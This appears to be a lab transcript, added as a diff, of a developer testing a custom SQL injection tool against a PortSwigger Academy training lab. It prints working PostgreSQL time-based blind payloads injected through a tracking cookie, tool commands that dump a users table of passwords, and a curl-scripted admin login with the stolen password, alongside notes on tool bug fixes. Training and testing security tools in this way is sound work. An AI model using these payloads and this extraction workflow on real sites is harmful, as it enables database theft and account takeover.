@@ -1,0 +1,164 @@
+# LAB-28 transcript — PortSwigger Academy "Blind SQL injection with time delays
+# and information retrieval". Injection point: the TrackingId analytics cookie.
+# No results, no errors, no response difference; the clock is the only channel,
+# and this time there is a credential table to read through it.
+#
+# Every [SUCCESS]/[STATS]/table block below is first-hand console output from the
+# run, copied from the tee'd logs.
+#
+# Code changed for this lab: the current-database fallback when -D is omitted
+# (internal/engine/engine.go) and live extraction progress
+# (internal/extract/progress.go). The character confirmation added for LAB-27
+# (internal/extract/confirm.go) was verified here.
+
+# ===========================================================================
+# PART 0 — the target
+# ===========================================================================
+
+$ curl -s -o /dev/null -w "code=%{http_code} time=%{time_total}\n" https://<lab>/
+code=200 time=0.635610
+
+$ curl -s -D- -o /dev/null https://<lab>/ | grep -i '^set-cookie'
+set-cookie: TrackingId=X1WrBoY4keKuZYsg; Secure; HttpOnly
+set-cookie: session=aJ7HyWx4mnCTFCTk3R3NzaXXH2T5GrU0; Secure; HttpOnly; SameSite=None
+
+# The page does not move: valid cookie, broken cookie, false condition — same
+# code, same size, same body. (Captured after the solve, so the size includes
+# the solved banner.)
+$ for c in "X1WrBoY4keKuZYsg" "X1WrBoY4keKuZYsg'" "X1WrBoY4keKuZYsg' AND '1'='2"; do
+    curl -sk -o /dev/null -w 'code=%{http_code} size=%{size_download} t=%{time_total}\n' \
+         https://<lab>/ -H "Cookie: TrackingId=$c"
+  done
+code=200 size=14597 t=0.928766
+code=200 size=14597 t=0.575080
+code=200 size=14597 t=0.576956
+
+# ===========================================================================
+# PART 1 — detection
+# ===========================================================================
+
+$ ./sqlex -u "https://<lab>/" --cookie "TrackingId=X1WrBoY4keKuZYsg" -t T -b \
+          --flush-session --time-sec 5 --threads 1
+
+[INFO] testing 'COOKIE' parameter 'TrackingId'
+[SUCCESS] 'TrackingId' is vulnerable
+  Backend  : PostgreSQL
+  Technique: time-based blind
+  Title    : PostgreSQL > 8.1 AND time-based blind (comment)
+  Payload  : ' AND 4564=(SELECT 4564 FROM PG_SLEEP(5))--
+  Evidence : baseline mean=0.60s stddev=0.01s max=0.61s threshold=4.36s; sleep(0) avg 0.55s, sleep(5) avg 5.56s, sleep(10) 10.61s — delay scales with the injected value
+
+[POC] curl -sS -k -i -H 'Cookie: TrackingId=X1WrBoY4keKuZYsg'\'' AND 4564=(SELECT 4564 FROM PG_SLEEP(5))--' 'https://<lab>/'
+
+[STATS] 118 requests in 97.9s
+
+# 0.60s mean with 0.01s of jitter. That baseline is what makes --time-sec 2
+# safe for the extraction below, and it is printed rather than assumed.
+
+# ===========================================================================
+# PART 2 — defect 29: -T/--dump with no -D did nothing at all
+# ===========================================================================
+
+$ ./sqlex -u "https://<lab>/" --cookie "TrackingId=X1WrBoY4keKuZYsg" -t T -b \
+          --time-sec 2 --threads 1 -T users -C username,password --dump --count
+
+[INFO] testing 'COOKIE' parameter 'TrackingId'
+[SUCCESS] 'TrackingId' is vulnerable
+  ...
+  Source   : replayed from session file (no re-detection)
+
+[STATS] 5 requests in 8.0s
+
+# No rows, no count, no error, exit status 0. Every enumeration block is gated
+# on cfg.DB != "", so with no -D the run fell through all of them silently.
+# Fixed in internal/engine/engine.go: resolve the current database and say so.
+# Verified live afterwards (PART 5).
+
+# ===========================================================================
+# PART 3 — the dump
+# ===========================================================================
+
+$ ./sqlex -u "https://<lab>/" --cookie "TrackingId=X1WrBoY4keKuZYsg" -t T -b \
+          --time-sec 2 --threads 1 -D public -T users -C username,password --count --dump
+
+[INFO] table 'public.users' has 3 entries
+
+[INFO] dumping table 'public.users' (3 rows)
+
++---------------+----------------------+
+| username      | password             |
++---------------+----------------------+
+| administrator | kt9b0kfbuk9eu2e1amj2 |
+| carlos        | 371l7ddx8bo6mozi8dg6 |
+| wiener        | 0r7abwknqyca83enedka |
++---------------+----------------------+
+[INFO] data saved to CSV under session directory
+
+[STATS] 793 requests in 1502.9s
+
+# 25 minutes, and during all of it the run printed nothing after the [SUCCESS]
+# block (defect 30). The only way to watch progress was the session database:
+$ sqlite3 ~/.sqlex/<host>/<hash>/session.sqlite "select * from storage;"
+1|3|1|recs_count_public_users
+2|administrator|13|dump_public_users_username_0
+3|kt9b0kfbuk9eu2e1amj2|20|dump_public_users_password_0
+4|carlos|6|dump_public_users_username_1
+5|371l7dd|20|dump_public_users_password_1
+
+# ===========================================================================
+# PART 4 — ground truth and the solve
+# ===========================================================================
+
+# Cross-check with a payload shape sqlex does not use: whole-string equality
+# rather than the per-character SUBSTR walk, so a systematic error in the walk
+# cannot reproduce itself. 8s of drain time between requests (this target
+# serialises sleeping queries).
+$ for pw in kt9b0kfbuk9eu2e1amj2 kt9b0kfbuk9eu2e1amjX; do
+    curl -sk -o /dev/null -w 't=%{time_total}\n' https://<lab>/ \
+      -H "Cookie: TrackingId=x' AND (SELECT CASE WHEN (SELECT password FROM users WHERE username='administrator')='$pw' THEN PG_SLEEP(5) ELSE PG_SLEEP(0) END) IS NOT NULL--"
+    sleep 8
+  done
+kt9b0kfbuk9eu2e1amj2 -> t=5.611715
+kt9b0kfbuk9eu2e1amjX -> t=0.645380
+
+# Log in as administrator.
+$ CSRF=$(curl -s -c jar.txt https://<lab>/login | grep -oP 'name="csrf" value="\K[^"]+')
+$ curl -s -i -b jar.txt -c jar.txt \
+    -d "csrf=$CSRF&username=administrator&password=kt9b0kfbuk9eu2e1amj2" https://<lab>/login | head -5
+HTTP/2 302
+location: /my-account?id=administrator
+set-cookie: session=aYGBSOueZ4zzv85m5FKlS03TufC3oURE; Secure; HttpOnly; SameSite=None
+
+$ curl -s -b jar.txt "https://<lab>/my-account?id=administrator" | grep -o 'Your username is: [a-z]*'
+Your username is: administrator
+
+$ curl -s https://<lab>/ | grep -oE "widgetcontainer-lab-status is-[a-z]+|Congratulations, you solved the lab"
+widgetcontainer-lab-status is-solved
+Congratulations, you solved the lab
+
+# ===========================================================================
+# PART 5 — verifying the two fixes on the live target
+# ===========================================================================
+
+$ ./sqlex -u "https://<lab>/" --cookie "TrackingId=X1WrBoY4keKuZYsg" -t T -b \
+          --time-sec 2 --threads 1 -T users --count
+
+[INFO] testing 'COOKIE' parameter 'TrackingId'
+[SUCCESS] 'TrackingId' is vulnerable
+  ...
+  Source   : replayed from session file (no re-detection)
+
+[INFO] current_db: p (1/6)[INFO] current_db: pu (2/6)[INFO] current_db: pub (3/6)[INFO] current_db: publ (4/6)[INFO] current_db: publi (5/6)[INFO] current_db: public (6/6)
+[INFO] no -D given, using current database 'public'
+[INFO] table 'public.users' has 3 entries
+
+[STATS] 64 requests in 123.3s
+
+# Same command shape that produced "5 requests, nothing" in PART 2, now doing
+# the work. The [INFO] current_db: line is the new progress output (redrawn in
+# place on a terminal; the \r characters collapse into one line in this log,
+# which is why a redirected run now prints only the finished value).
+#
+# 'public', not 'publtc' — the character confirmation added for LAB-27 running
+# on a live target. None of the six dumped values raised a
+# "could not be confirmed" warning.
